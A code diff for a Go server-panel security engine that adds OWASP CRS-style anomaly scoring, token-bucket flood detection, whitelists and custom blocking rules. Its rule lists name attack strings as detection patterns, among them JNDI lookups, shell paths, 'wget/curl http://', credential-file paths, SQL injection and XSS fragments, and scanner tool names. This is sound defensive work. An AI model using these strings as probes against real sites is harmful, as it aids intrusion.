@@ -2,10 +2,12 @@ package security
 
 import (
 	"fmt"
-	"math/rand"
+	"net"
 	"net/url"
+	"regexp"
 	"strings"
 	"sync"
+	"sync/atomic"
 	"time"
 
 	"trace-panel/internal/enricher"
@@ -15,88 +17,138 @@ import (
 	"trace-panel/internal/storage"
 )
 
-type wafSignature struct {
+type crsRule struct {
+	id       string
 	category string
 	severity string
 	label    string
+	score    int
 	keywords []string
 }
 
-var wafSignatures = []wafSignature{
+// OWASP CRS-inspired weighted anomaly rules: single weak tokens score 2-3 (below default threshold 5),
+// whereas multi-token syntactic exploit payloads or compound indicators cross threshold >= 5.
+var crsRules = []crsRule{
 	{
-		category: "rce",
-		severity: "critical",
-		label:    "远程命令/代码执行 (RCE)",
+		id: "CRS-932100", category: "rce", severity: "critical", label: "远程命令/代码执行 (RCE)", score: 6,
 		keywords: []string{
-			"${jndi:", "jndi:ldap", "jndi:rmi", "/bin/sh", "/bin/bash", "cmd.exe",
-			"powershell", "php://input", "invokefunction", "call_user_func_array",
-			"eval(base64_decode", "Runtime.getRuntime", "wget http", "curl http",
+			"${jndi:", "jndi:ldap", "jndi:rmi", "/bin/sh", "/bin/bash", "cmd.exe /c",
+			"php://input", "invokefunction", "call_user_func_array", "eval(base64_decode",
+			"runtime.getruntime", "wget http://", "curl http://",
 		},
 	},
 	{
-		category: "sqli",
-		severity: "high",
-		label:    "SQL 注入攻击 (SQLi)",
+		id: "CRS-942100", category: "sqli", severity: "high", label: "SQL 注入联合查询 (SQLi)", score: 6,
 		keywords: []string{
-			"union select", "union all select", "information_schema", "benchmark(",
-			"sleep(", "pg_sleep(", "waitfor delay", "extractvalue(", "updatexml(",
-			"' or '1'='1", "\" or \"1\"=\"1", "' or 1=1", "concat(0x", "load_file(",
+			"union select", "union all select", "information_schema.", "extractvalue(",
+			"updatexml(", "' or '1'='1", "\" or \"1\"=\"1", "' or 1=1--", "waitfor delay", "pg_sleep(",
 		},
 	},
 	{
-		category: "xss",
-		severity: "medium",
-		label:    "跨站脚本攻击 (XSS)",
+		id: "CRS-942200", category: "sqli", severity: "medium", label: "SQL 盲注与函数探测", score: 3,
 		keywords: []string{
-			"<script", "javascript:", "onerror=", "onload=", "onmouseover=",
-			"<svg/onload", "document.cookie", "<iframe", "alert(1)",
+			"benchmark(", "sleep(", "load_file(", "group_concat(", "0x3a,0x", "and 1=1", "and 1=2",
 		},
 	},
 	{
-		category: "lfi",
-		severity: "high",
-		label:    "目录穿越与文件包含 (LFI)",
+		id: "CRS-941100", category: "xss", severity: "high", label: "跨站脚本攻击载荷 (XSS)", score: 5,
 		keywords: []string{
-			"../", "..\\", "/etc/passwd", "/etc/shadow", "/proc/self/environ",
-			"c:\\windows\\win.ini", "boot.ini",
+			"<script>", "<script ", "javascript:alert", "<svg/onload", "onerror=alert", "document.cookie",
 		},
 	},
 	{
-		category: "sensitive_probe",
-		severity: "medium",
-		label:    "敏感文件与后台探测",
+		id: "CRS-941200", category: "xss", severity: "medium", label: "可疑事件注入特征", score: 2,
 		keywords: []string{
-			"/.env", "/.git/config", "/wp-login.php", "/xmlrpc.php", "/phpmyadmin",
-			"/pma/", "/adminer", "/actuator/env", "/vendor/phpunit", ".sql.gz",
-			"/backup.zip", "/www.zip", "/config.php.bak",
+			"onerror=", "onload=", "onmouseover=", "<iframe",
+		},
+	},
+	{
+		id: "CRS-930100", category: "lfi", severity: "high", label: "目录穿越与敏感系统文件读取", score: 6,
+		keywords: []string{
+			"/etc/passwd", "/etc/shadow", "/proc/self/environ", "windows\\win.ini", "../../..", "..\\..\\",
+		},
+	},
+	{
+		id: "CRS-930200", category: "sensitive_probe", severity: "medium", label: "敏感配置文件与源码泄露探测", score: 5,
+		keywords: []string{
+			"/.env", "/.git/config", "/actuator/env", "/vendor/phpunit", ".sql.gz", "/backup.zip", "/www.zip", "/config.php.bak",
 		},
 	},
 }
 
-var scannerUAs = []string{
-	"sqlmap", "nuclei", "xray", "acunetix", "awvs", "nikto", "nessus",
-	"masscan", "zgrab", "nmap", "dirbuster", "gobuster", "feroxbuster", "wpscan",
+var scannerRules = []struct {
+	kw    string
+	id    string
+	score int
+}{
+	{"sqlmap", "CRS-913100", 7},
+	{"nuclei", "CRS-913101", 7},
+	{"xray", "CRS-913102", 7},
+	{"acunetix", "CRS-913103", 7},
+	{"awvs", "CRS-913104", 7},
+	{"nikto", "CRS-913105", 6},
+	{"masscan", "CRS-913106", 6},
+	{"zgrab", "CRS-913107", 6},
+	{"nmap", "CRS-913108", 6},
+	{"dirbuster", "CRS-913109", 6},
+	{"gobuster", "CRS-913110", 6},
+	{"wpscan", "CRS-913111", 6},
 }
 
-type ipRateSlot struct {
-	windowID int64
-	count    int
-	wafHits  int
-	wafWinID int64
+// Verified official search engine crawler prefixes (exempted from CC token-bucket throttling)
+var verifiedSpiderCIDRs = []string{
+	"220.181.108.0/24", "111.206.198.0/24", "111.206.221.0/24", "180.76.15.0/24", // Baidu
+	"66.249.64.0/19", "66.249.80.0/20",                                            // Googlebot
+	"157.55.39.0/24", "40.77.167.0/24", "207.46.13.0/24",                          // Bingbot
+	"111.225.148.0/22",                                                            // Bytespider
 }
 
-// Engine coordinates real-time L7 CC detection, passive WAF scanning, L3/L4 DDoS telemetry,
-// SSH brute-force monitoring, SSL cert checks, auto-mitigation, and Webhook notifications.
+// CrowdSec-inspired per-IP token bucket + behavioral window tracker
+type ipBehaviorBucket struct {
+	tokens        float64
+	lastRefillMs  int64
+	winID         int64
+	winReqs       int
+	winErrors     int
+	lastPath      string
+	samePathReqs  int
+	alertedWinID  int64
+	wafWinID      int64
+	wafHighHits   int
+}
+
+type compiledCustomRule struct {
+	rule  model.CustomDefenseRule
+	regex *regexp.Regexp
+}
+
+type customRuleCounter struct {
+	winID int64
+	count int
+}
+
+// Engine coordinates Whitelist Pre-filtering, Custom Defense Rules, CrowdSec Token-Bucket CC Detection,
+// OWASP CRS Anomaly Scoring WAF, L3/L4 DDoS telemetry, SSH brute-force guard, and SSL inspection.
 type Engine struct {
 	store   *storage.Engine
 	fw      *firewall.Manager
 	locator *enricher.IPLocator
 	webhook *notify.Dispatcher
 
-	rateMu   sync.Mutex
-	ipRates  map[string]*ipRateSlot
-	err5xxTs int64
-	err5xxCt int
+	ruleMu       sync.RWMutex
+	wlNets       []*net.IPNet
+	wlExactIPs   map[string]bool
+	wlURIs       []string
+	customRules  []compiledCustomRule
+	spiderNets   []*net.IPNet
+
+	rateMu      sync.Mutex
+	buckets     map[string]*ipBehaviorBucket
+	ruleHits    map[string]*customRuleCounter
+	err5xxTs    int64
+	err5xxCt    int
+
+	directCDNHits atomic.Int64
 
 	netMu      sync.RWMutex
 	latestNet  model.NetworkTelemetry
@@ -110,13 +162,21 @@ type Engine struct {
 
 func NewEngine(store *storage.Engine, fw *firewall.Manager, locator *enricher.IPLocator, webhook *notify.Dispatcher) *Engine {
 	eng := &Engine{
-		store:   store,
-		fw:      fw,
-		locator: locator,
-		webhook: webhook,
-		ipRates: make(map[string]*ipRateSlot),
-		stopCh:  make(chan struct{}),
+		store:      store,
+		fw:         fw,
+		locator:    locator,
+		webhook:    webhook,
+		wlExactIPs: make(map[string]bool),
+		buckets:    make(map[string]*ipBehaviorBucket),
+		ruleHits:   make(map[string]*customRuleCounter),
+		stopCh:     make(chan struct{}),
 	}
+	for _, raw := range verifiedSpiderCIDRs {
+		if _, n, err := net.ParseCIDR(raw); err == nil {
+			eng.spiderNets = append(eng.spiderNets, n)
+		}
+	}
+	eng.ReloadRulesAndWhitelist()
 	go eng.networkAndSSHLoop()
 	go eng.sslInspectionLoop()
 	return eng
@@ -126,7 +186,96 @@ func (e *Engine) Stop() {
 	close(e.stopCh)
 }
 
-// InspectEntry analyzes every incoming access log entry in real time without blocking log ingestion.
+func (e *Engine) DirectCDNHits() int64 {
+	return e.directCDNHits.Load()
+}
+
+// ReloadRulesAndWhitelist refreshes in-memory whitelist & custom defense rules immediately on config/rule edits.
+func (e *Engine) ReloadRulesAndWhitelist() {
+	wlEntries, _ := e.store.ListWhitelistEntries("all")
+	var nets []*net.IPNet
+	exactIPs := make(map[string]bool)
+	var uris []string
+
+	for _, it := range wlEntries {
+		val := strings.TrimSpace(it.Value)
+		if val == "" {
+			continue
+		}
+		if it.Type == "uri" {
+			uris = append(uris, val)
+		} else {
+			if strings.Contains(val, "/") {
+				if _, n, err := net.ParseCIDR(val); err == nil {
+					nets = append(nets, n)
+				}
+			} else {
+				exactIPs[val] = true
+			}
+		}
+	}
+
+	rawRules, _ := e.store.ListCustomRules()
+	var compiled []compiledCustomRule
+	for _, r := range rawRules {
+		if !r.Enabled {
+			continue
+		}
+		cr := compiledCustomRule{rule: r}
+		if r.Operator == "regex" && r.Pattern != "" {
+			re, err := regexp.Compile(r.Pattern)
+			if err != nil {
+				continue
+			}
+			cr.regex = re
+		}
+		compiled = append(compiled, cr)
+	}
+
+	e.ruleMu.Lock()
+	e.wlNets = nets
+	e.wlExactIPs = exactIPs
+	e.wlURIs = uris
+	e.customRules = compiled
+	e.ruleMu.Unlock()
+}
+
+func (e *Engine) isWhitelisted(ipStr, uriPath string) bool {
+	e.ruleMu.RLock()
+	defer e.ruleMu.RUnlock()
+
+	if e.wlExactIPs[ipStr] {
+		return true
+	}
+	if parsed := net.ParseIP(ipStr); parsed != nil {
+		for _, n := range e.wlNets {
+			if n.Contains(parsed) {
+				return true
+			}
+		}
+	}
+	for _, u := range e.wlURIs {
+		if uriPath == u || strings.HasPrefix(uriPath, u) {
+			return true
+		}
+	}
+	return false
+}
+
+func (e *Engine) isVerifiedSpiderIP(ipStr string) bool {
+	parsed := net.ParseIP(ipStr)
+	if parsed == nil {
+		return false
+	}
+	for _, n := range e.spiderNets {
+		if n.Contains(parsed) {
+			return true
+		}
+	}
+	return false
+}
+
+// InspectEntry evaluates Whitelist -> Custom Rules -> CrowdSec Token-Bucket CC -> OWASP CRS Anomaly Scoring.
 func (e *Engine) InspectEntry(ent *model.LogEntry) {
 	if ent == nil || ent.RemoteIP == "" || ent.Country == "本地网络" {
 		return
@@ -135,13 +284,28 @@ func (e *Engine) InspectEntry(ent *model.LogEntry) {
 	sec := settings.Security
 	now := time.Now().Unix()
 
-	// CRITICAL SAFETY: Never trigger real-time CC rate-limit or firewall auto-ban on historical/replayed log lines!
-	isLiveTraffic := ent.Timestamp > 0 && (now-ent.Timestamp) <= 30 && (ent.Timestamp-now) <= 30
-	if !isLiveTraffic {
+	// Never trigger real-time rate-limiting or firewall bans on historical/replayed log lines (>30s old)
+	if ent.Timestamp <= 0 || (now-ent.Timestamp) > 30 || (ent.Timestamp-now) > 30 {
 		return
 	}
 
-	// 1. Track 5xx spike alerting
+	// Stage 0.A: Never treat known CDN Edge Node IPs as attackers; record unconfigured-real_ip hint instead
+	if parsed := net.ParseIP(ent.RemoteIP); parsed != nil && enricher.IsKnownPublicCDN(parsed, settings.CustomCDNBlocks) {
+		e.directCDNHits.Add(1)
+		return
+	}
+
+	// Stage 0.B: Pre-filter against IP/CIDR and URI Whitelist
+	if e.isWhitelisted(ent.RemoteIP, ent.Path) {
+		return
+	}
+
+	// Stage 1: Evaluate User Custom Defense Rules (sorted by Priority; "allow" rules bypass everything)
+	if handled := e.evaluateCustomRules(ent, settings); handled {
+		return
+	}
+
+	// Track 5xx availability spike alerting
 	if ent.Status >= 500 {
 		e.rateMu.Lock()
 		minSlot := now / 60
@@ -157,66 +321,115 @@ func (e *Engine) InspectEntry(ent *model.LogEntry) {
 				settings.Webhook,
 				"5xx_spike_"+ent.SiteID,
 				"网站 5xx 服务端异常激增告警",
-				fmt.Sprintf("- **站点**: %s\n- **最近 1 分钟 5xx 次数**: >= 25 次\n- **最近触发接口**: `%s`\n- **状态码**: `%d`",
+				fmt.Sprintf("- **站点**: %s\n- **最近 1 分钟 5xx 次数**: >= 25 次\n- **最近触发接口**: `%s` (`%d`)",
 					ent.Host, ent.URI, ent.Status),
 			)
 		}
 	}
 
-	// 2. Sliding-window L7 CC Flood & WAF counter
-	winSec := int64(sec.CCWindowSec)
-	if winSec <= 0 {
-		winSec = 10
+	// Stage 2: CrowdSec Behavioral Token-Bucket CC Flood Engine
+	// Strip static resources & verified official search spiders to prevent false positives
+	if sec.EnableCCDetect && ent.IsPV && !e.isVerifiedSpiderIP(ent.RemoteIP) {
+		e.inspectCrowdSecCC(ent, settings)
 	}
-	winID := now / winSec
-	wafWinID := now / 300 // 5-minute WAF accumulation window
 
-	e.rateMu.Lock()
-	if len(e.ipRates) > 100000 {
-		e.ipRates = make(map[string]*ipRateSlot)
+	// Stage 3: OWASP CRS Anomaly Scoring + CMS Exclusion Engine
+	if sec.EnableWAFDetect {
+		e.inspectOWASPAnomalyWAF(ent, settings)
 	}
-	slot := e.ipRates[ent.RemoteIP]
-	if slot == nil {
-		slot = &ipRateSlot{windowID: winID, wafWinID: wafWinID}
-		e.ipRates[ent.RemoteIP] = slot
-	}
-	if slot.windowID != winID {
-		slot.windowID = winID
-		slot.count = 0
-	}
-	if slot.wafWinID != wafWinID {
-		slot.wafWinID = wafWinID
-		slot.wafHits = 0
-	}
-	// Count non-spider dynamic/page hits toward CC threshold
-	if ent.SpiderName == "" {
-		slot.count++
-	}
-	curCCCount := slot.count
-	e.rateMu.Unlock()
+}
 
-	if sec.EnableCCDetect && sec.CCThresholdReqs > 0 && curCCCount == sec.CCThresholdReqs {
-		autoBanned := false
-		if sec.AutoMitigate {
-			if _, err := e.fw.BlockIP(
-				ent.RemoteIP,
-				fmt.Sprintf("自动防御: CC 洪泛 (%ds 内达 %d 请求)", winSec, curCCCount),
-				ent.SiteID,
-				"",
-				sec.AutoBanDurationSec,
-			); err == nil {
-				autoBanned = true
+func (e *Engine) evaluateCustomRules(ent *model.LogEntry, settings model.PanelSettings) bool {
+	e.ruleMu.RLock()
+	rules := e.customRules
+	e.ruleMu.RUnlock()
+	if len(rules) == 0 {
+		return false
+	}
+
+	queryPart := ""
+	if qIdx := strings.IndexByte(ent.URI, '?'); qIdx >= 0 && qIdx+1 < len(ent.URI) {
+		queryPart = ent.URI[qIdx+1:]
+	}
+
+	for _, cr := range rules {
+		r := cr.rule
+		var fieldVal string
+		switch r.Field {
+		case "uri":
+			fieldVal = ent.Path
+		case "query":
+			fieldVal = queryPart
+		case "ua":
+			fieldVal = ent.UserAgent
+		case "ip":
+			fieldVal = ent.RemoteIP
+		case "referer":
+			fieldVal = ent.Referer
+		case "method":
+			fieldVal = ent.Method
+		case "post_body":
+			fieldVal = ent.PostBody
+		case "country":
+			fieldVal = ent.Country
+		case "province":
+			fieldVal = ent.Province
+		default:
+			fieldVal = ent.URI
+		}
+
+		matched := matchOperator(fieldVal, r.Operator, r.Pattern, cr.regex)
+		if !matched {
+			continue
+		}
+
+		// Check optional frequency window threshold
+		if r.WindowSec > 0 && r.Threshold > 1 {
+			now := time.Now().Unix()
+			winID := now / int64(r.WindowSec)
+			key := r.ID + "|" + ent.RemoteIP
+			e.rateMu.Lock()
+			cnt := e.ruleHits[key]
+			if cnt == nil || cnt.winID != winID {
+				cnt = &customRuleCounter{winID: winID, count: 0}
+				e.ruleHits[key] = cnt
+			}
+			cnt.count++
+			curCnt := cnt.count
+			e.rateMu.Unlock()
+			if curCnt < r.Threshold {
+				continue
 			}
 		}
-		qps := float64(curCCCount) / float64(winSec)
-		ev := model.SecurityEvent{
+
+		e.store.IncrementCustomRuleHit(r.ID)
+
+		if r.Action == "allow" {
+			return true // Bypass all subsequent CC & WAF checks
+		}
+
+		banned := false
+		if r.Action == "block" {
+			dur := r.BanDuration
+			if dur < 0 {
+				dur = settings.Security.AutoBanDurationSec
+			}
+			if _, err := e.fw.BlockIP(ent.RemoteIP, "自定义规则封禁: "+r.Name, ent.SiteID, "", dur); err == nil {
+				banned = true
+			}
+		}
+
+		_ = e.store.RecordSecurityEvent(model.SecurityEvent{
 			Timestamp:      ent.Timestamp,
 			NodeID:         ent.NodeID,
 			SiteID:         ent.SiteID,
 			SiteName:       ent.Host,
-			Category:       "cc_flood",
-			Severity:       "critical",
-			AttackLabel:    "CC 应用层高频洪泛",
+			Category:       "custom_rule",
+			Severity:       boolStr(r.Action == "block", "critical", "high"),
+			AttackLabel:    "自定义策略: " + r.Name,
+			RuleID:         r.ID,
+			AnomalyScore:   10,
+			ScoreBreakdown: fmt.Sprintf("命中自定义规则 [%s] (%s %s %s)", r.Name, r.Field, r.Operator, r.Pattern),
 			SourceIP:       ent.RemoteIP,
 			Country:        ent.Country,
 			Province:       ent.Province,
@@ -224,48 +437,260 @@ func (e *Engine) InspectEntry(ent *model.LogEntry) {
 			ISP:            ent.ISP,
 			Method:         ent.Method,
 			TargetURI:      ent.URI,
-			PayloadSnippet: fmt.Sprintf("%ds 内突发 %d 次请求 (约 %.1f QPS)", winSec, curCCCount, qps),
-			AutoBanned:     autoBanned,
-			HitCount:       int64(curCCCount),
+			UserAgent:      ent.UserAgent,
+			PayloadSnippet: truncateStr(fieldVal, 180),
+			AutoBanned:     banned,
+			HitCount:       1,
+		})
+		return true
+	}
+	return false
+}
+
+func matchOperator(val, op, pattern string, re *regexp.Regexp) bool {
+	if op == "ip" || (strings.Contains(pattern, "/") && net.ParseIP(val) != nil) {
+		if _, cidr, err := net.ParseCIDR(pattern); err == nil {
+			return cidr.Contains(net.ParseIP(val))
 		}
-		_ = e.store.RecordSecurityEvent(ev)
-
-		if settings.Webhook.OnCCAttack {
-			e.webhook.NotifyIfAllowed(
-				settings.Webhook,
-				"cc_"+ent.RemoteIP,
-				"检测到 CC 高频洪泛攻击",
-				fmt.Sprintf("- **受攻站点**: %s\n- **攻击源 IP**: `%s` (%s %s %s)\n- **攻击速率**: %ds 内 %d 次 (%.1f QPS)\n- **目标接口**: `%s`\n- **自动处置**: %s",
-					ent.Host, ent.RemoteIP, ent.Country, ent.Province, ent.ISP, winSec, curCCCount, qps, ent.URI,
-					boolLabel(autoBanned, "已由内核防火墙自动封禁", "仅告警记录")),
-			)
+	}
+	vLow := strings.ToLower(val)
+	pLow := strings.ToLower(pattern)
+	switch op {
+	case "equals":
+		return vLow == pLow
+	case "prefix":
+		return strings.HasPrefix(vLow, pLow)
+	case "not_contains":
+		return !strings.Contains(vLow, pLow)
+	case "regex":
+		if re != nil {
+			return re.MatchString(val)
 		}
+		return false
+	default: // "contains"
+		return pLow != "" && strings.Contains(vLow, pLow)
 	}
+}
 
-	// 3. Passive WAF Vulnerability & Malicious Scanner Inspection
-	if !sec.EnableWAFDetect {
-		return
+func (e *Engine) inspectCrowdSecCC(ent *model.LogEntry, settings model.PanelSettings) {
+	sec := settings.Security
+	burst, refillQPS := resolveCCParams(sec)
+	winSec := int64(sec.CCWindowSec)
+	if winSec <= 0 {
+		winSec = 10
 	}
-
-	cat, sev, label, matched := detectWAFThreat(ent)
-	if cat == "" {
-		return
-	}
+	nowMs := time.Now().UnixMilli()
+	winID := (nowMs / 1000) / winSec
 
 	e.rateMu.Lock()
-	slot = e.ipRates[ent.RemoteIP]
-	var wafHits int
-	if slot != nil {
-		slot.wafHits++
-		wafHits = slot.wafHits
+	if len(e.buckets) > 80000 {
+		e.buckets = make(map[string]*ipBehaviorBucket)
 	}
+	b := e.buckets[ent.RemoteIP]
+	if b == nil {
+		b = &ipBehaviorBucket{
+			tokens:       float64(burst),
+			lastRefillMs: nowMs,
+			winID:        winID,
+		}
+		e.buckets[ent.RemoteIP] = b
+	}
+
+	// Refill tokens proportional to elapsed milliseconds
+	elapsedSec := float64(nowMs-b.lastRefillMs) / 1000.0
+	if elapsedSec > 0 {
+		b.tokens += elapsedSec * refillQPS
+		if b.tokens > float64(burst) {
+			b.tokens = float64(burst)
+		}
+		b.lastRefillMs = nowMs
+	}
+	b.tokens -= 1.0
+
+	if b.winID != winID {
+		b.winID = winID
+		b.winReqs = 0
+		b.winErrors = 0
+		b.samePathReqs = 0
+		b.lastPath = ent.Path
+	}
+	b.winReqs++
+	if ent.Status >= 400 {
+		b.winErrors++
+	}
+	if ent.Path == b.lastPath {
+		b.samePathReqs++
+	} else if b.samePathReqs <= 1 {
+		b.lastPath = ent.Path
+		b.samePathReqs = 1
+	}
+
+	exhausted := b.tokens <= 0
+	alreadyAlerted := b.alertedWinID == winID
+	winReqs := b.winReqs
+	winErrors := b.winErrors
+	samePath := b.samePathReqs
+	if exhausted && !alreadyAlerted {
+		// Require behavioral confirmation to prevent false positives on heavy SPA users
+		sameRatio := float64(samePath) / float64(maxIntVal(1, winReqs))
+		errRatio := float64(winErrors) / float64(maxIntVal(1, winReqs))
+		isScriptBot := ent.DeviceType == "Bot" || ent.UserAgent == ""
+		extremeFlood := float64(winReqs)/float64(winSec) > refillQPS*2.2
+
+		confirmed := sec.SensitivityLevel == "strict" || sameRatio >= 0.70 || errRatio >= 0.35 || isScriptBot || extremeFlood
+		if confirmed {
+			b.alertedWinID = winID
+			e.rateMu.Unlock()
+
+			autoBanned := false
+			if sec.AutoMitigate {
+				if _, err := e.fw.BlockIP(
+					ent.RemoteIP,
+					fmt.Sprintf("CrowdSec自动防御: CC洪泛 (%ds内 %d 动态请求)", winSec, winReqs),
+					ent.SiteID,
+					"",
+					sec.AutoBanDurationSec,
+				); err == nil {
+					autoBanned = true
+				}
+			}
+			qps := float64(winReqs) / float64(winSec)
+			reason := fmt.Sprintf("令牌桶耗尽(容量%d) · %ds内 %d 次动态请求(%.1f QPS) · 单接口集中度 %.0f%% · 异常状态率 %.0f%%",
+				burst, winSec, winReqs, qps, sameRatio*100, errRatio*100)
+
+			_ = e.store.RecordSecurityEvent(model.SecurityEvent{
+				Timestamp:      ent.Timestamp,
+				NodeID:         ent.NodeID,
+				SiteID:         ent.SiteID,
+				SiteName:       ent.Host,
+				Category:       "cc_flood",
+				Severity:       "critical",
+				AttackLabel:    "CC 应用层高频洪泛",
+				RuleID:         "CROWDSEC-HTTP-FLOOD",
+				AnomalyScore:   10,
+				ScoreBreakdown: reason,
+				SourceIP:       ent.RemoteIP,
+				Country:        ent.Country,
+				Province:       ent.Province,
+				City:           ent.City,
+				ISP:            ent.ISP,
+				Method:         ent.Method,
+				TargetURI:      ent.URI,
+				UserAgent:      ent.UserAgent,
+				PayloadSnippet: reason,
+				AutoBanned:     autoBanned,
+				HitCount:       int64(winReqs),
+			})
+
+			if settings.Webhook.OnCCAttack {
+				e.webhook.NotifyIfAllowed(
+					settings.Webhook,
+					"cc_"+ent.RemoteIP,
+					"检测到 CC 应用层高频洪泛攻击",
+					fmt.Sprintf("- **受攻站点**: %s\n- **攻击源 IP**: `%s` (%s %s %s)\n- **判定依据**: %s\n- **目标接口**: `%s`\n- **自动处置**: %s",
+						ent.Host, ent.RemoteIP, ent.Country, ent.Province, ent.ISP, reason, ent.URI,
+						boolStr(autoBanned, "已由内核防火墙自动拦截(80/443)", "仅记录告警")),
+				)
+			}
+			return
+		}
+	}
+	e.rateMu.Unlock()
+}
+
+func (e *Engine) inspectOWASPAnomalyWAF(ent *model.LogEntry, settings model.PanelSettings) {
+	sec := settings.Security
+
+	// Built-in CMS admin editor exclusions (prevents false positives when editing posts/SQL in WordPress, Halo, Typecho, phpMyAdmin)
+	if sec.EnableCMSExclusions && ent.Status >= 200 && ent.Status < 400 {
+		pLow := strings.ToLower(ent.Path)
+		if strings.HasPrefix(pLow, "/wp-admin/") || strings.HasPrefix(pLow, "/wp-json/wp/") ||
+			strings.HasPrefix(pLow, "/apis/api.console.halo.run/") || strings.HasPrefix(pLow, "/admin/write-") ||
+			(strings.HasPrefix(pLow, "/phpmyadmin/") && ent.Method == "POST") {
+			return
+		}
+	}
+
+	threshold := resolveWAFThreshold(sec)
+	totalScore := 0
+	var breakdowns []string
+	topCat := ""
+	topSev := "medium"
+	topLabel := ""
+	topRuleID := ""
+	topSnippet := ""
+
+	uaLower := strings.ToLower(ent.UserAgent)
+	for _, sr := range scannerRules {
+		if strings.Contains(uaLower, sr.kw) {
+			totalScore += sr.score
+			breakdowns = append(breakdowns, fmt.Sprintf("%s(扫描器:%s +%d分)", sr.id, sr.kw, sr.score))
+			topCat = "scanner"
+			topSev = "high"
+			topLabel = "自动化漏洞扫描器探测"
+			topRuleID = sr.id
+			topSnippet = "UA: " + truncateStr(ent.UserAgent, 140)
+			break
+		}
+	}
+
+	decodedURI, err := url.QueryUnescape(ent.URI)
+	if err != nil {
+		decodedURI = ent.URI
+	}
+	combined := strings.ToLower(decodedURI + " " + ent.Referer + " " + ent.PostBody)
+
+	for _, rule := range crsRules {
+		for _, kw := range rule.keywords {
+			if strings.Contains(combined, kw) {
+				totalScore += rule.score
+				breakdowns = append(breakdowns, fmt.Sprintf("%s(特征:%s +%d分)", rule.id, kw, rule.score))
+				if topCat == "" || rule.score >= 6 {
+					topCat = rule.category
+					topSev = rule.severity
+					topLabel = rule.label
+					topRuleID = rule.id
+					sample := decodedURI
+					if ent.PostBody != "" && strings.Contains(strings.ToLower(ent.PostBody), kw) {
+						sample = "POST: " + ent.PostBody
+					}
+					topSnippet = fmt.Sprintf("[%s] %s", kw, truncateStr(sample, 160))
+				}
+				break // Count at most once per CRS rule group
+			}
+		}
+	}
+
+	if totalScore < threshold || topCat == "" {
+		return
+	}
+
+	if totalScore >= 8 {
+		topSev = "critical"
+	}
+
+	now := time.Now().Unix()
+	wafWinID := now / 300
+	var wafHits int
+	e.rateMu.Lock()
+	b := e.buckets[ent.RemoteIP]
+	if b == nil {
+		b = &ipBehaviorBucket{tokens: 60, lastRefillMs: time.Now().UnixMilli()}
+		e.buckets[ent.RemoteIP] = b
+	}
+	if b.wafWinID != wafWinID {
+		b.wafWinID = wafWinID
+		b.wafHighHits = 0
+	}
+	b.wafHighHits++
+	wafHits = b.wafHighHits
 	e.rateMu.Unlock()
 
 	autoBanned := false
-	if sec.AutoMitigate && sec.WAFAutoBanHits > 0 && wafHits >= sec.WAFAutoBanHits && (sev == "critical" || sev == "high") {
+	if sec.AutoMitigate && sec.WAFAutoBanHits > 0 && wafHits >= sec.WAFAutoBanHits && (topSev == "critical" || topSev == "high") {
 		if _, err := e.fw.BlockIP(
 			ent.RemoteIP,
-			fmt.Sprintf("自动防御: %s 累计触发 %d 次", label, wafHits),
+			fmt.Sprintf("OWASP自动防御: %s 累计触发 %d 次 (评分 %d)", topLabel, wafHits, totalScore),
 			ent.SiteID,
 			"",
 			sec.AutoBanDurationSec,
@@ -274,14 +699,19 @@ func (e *Engine) InspectEntry(ent *model.LogEntry) {
 		}
 	}
 
+	scoreSummary := fmt.Sprintf("总异常分 %d (阈值 %d): %s", totalScore, threshold, strings.Join(breakdowns, " + "))
+
 	_ = e.store.RecordSecurityEvent(model.SecurityEvent{
 		Timestamp:      ent.Timestamp,
 		NodeID:         ent.NodeID,
 		SiteID:         ent.SiteID,
 		SiteName:       ent.Host,
-		Category:       cat,
-		Severity:       sev,
-		AttackLabel:    label,
+		Category:       topCat,
+		Severity:       topSev,
+		AttackLabel:    topLabel,
+		RuleID:         topRuleID,
+		AnomalyScore:   totalScore,
+		ScoreBreakdown: scoreSummary,
 		SourceIP:       ent.RemoteIP,
 		Country:        ent.Country,
 		Province:       ent.Province,
@@ -289,128 +719,65 @@ func (e *Engine) InspectEntry(ent *model.LogEntry) {
 		ISP:            ent.ISP,
 		Method:         ent.Method,
 		TargetURI:      ent.URI,
-		PayloadSnippet: matched,
+		UserAgent:      ent.UserAgent,
+		PayloadSnippet: topSnippet,
 		AutoBanned:     autoBanned,
 		HitCount:       1,
 	})
 
-	if (sev == "critical" || autoBanned) && settings.Webhook.OnWebVuln {
+	if (topSev == "critical" || autoBanned) && settings.Webhook.OnWebVuln {
 		e.webhook.NotifyIfAllowed(
 			settings.Webhook,
-			"waf_"+cat+"_"+ent.RemoteIP,
-			"高危 Web 漏洞利用攻击拦截告警",
-			fmt.Sprintf("- **攻击类型**: %s\n- **目标站点**: %s\n- **攻击源 IP**: `%s` (%s %s)\n- **请求路径**: `%s %s`\n- **命中特征**: `%s`\n- **自动处置**: %s",
-				label, ent.Host, ent.RemoteIP, ent.Country, ent.Province, ent.Method, ent.URI, matched,
-				boolLabel(autoBanned, "已由内核防火墙自动拉黑", "已审计记录")),
+			"waf_"+topCat+"_"+ent.RemoteIP,
+			"高危 Web 漏洞利用攻击告警",
+			fmt.Sprintf("- **攻击类型**: %s (`%s`)\n- **异常评分**: %s\n- **目标站点**: %s\n- **攻击源 IP**: `%s` (%s %s)\n- **请求路径**: `%s %s`\n- **自动处置**: %s",
+				topLabel, topRuleID, scoreSummary, ent.Host, ent.RemoteIP, ent.Country, ent.Province, ent.Method, ent.URI,
+				boolStr(autoBanned, "已由内核防火墙自动拦截(80/443)", "已审计记录")),
 		)
 	}
 }
 
-func detectWAFThreat(ent *model.LogEntry) (category, severity, label, snippet string) {
-	uaLower := strings.ToLower(ent.UserAgent)
-	for _, sc := range scannerUAs {
-		if strings.Contains(uaLower, sc) {
-			return "scanner", "high", "恶意漏洞扫描器探测", "UA: " + truncateStr(ent.UserAgent, 120)
+func resolveCCParams(sec model.SecurityPolicy) (burst int, refillQPS float64) {
+	burst = sec.CCBurstCapacity
+	refillQPS = sec.CCSustainedQPS
+	switch sec.SensitivityLevel {
+	case "relaxed":
+		if burst <= 0 {
+			burst = 100
+		}
+		if refillQPS <= 0 {
+			refillQPS = 22.0
+		}
+	case "strict":
+		if burst <= 0 {
+			burst = 35
+		}
+		if refillQPS <= 0 {
+			refillQPS = 7.0
+		}
+	default: // "balanced"
+		if burst <= 0 {
+			burst = 60
+		}
+		if refillQPS <= 0 {
+			refillQPS = 12.0
 		}
 	}
-
-	// Decode URL percent-encoding once for accurate signature matching
-	decodedURI, err := url.QueryUnescape(ent.URI)
-	if err != nil {
-		decodedURI = ent.URI
-	}
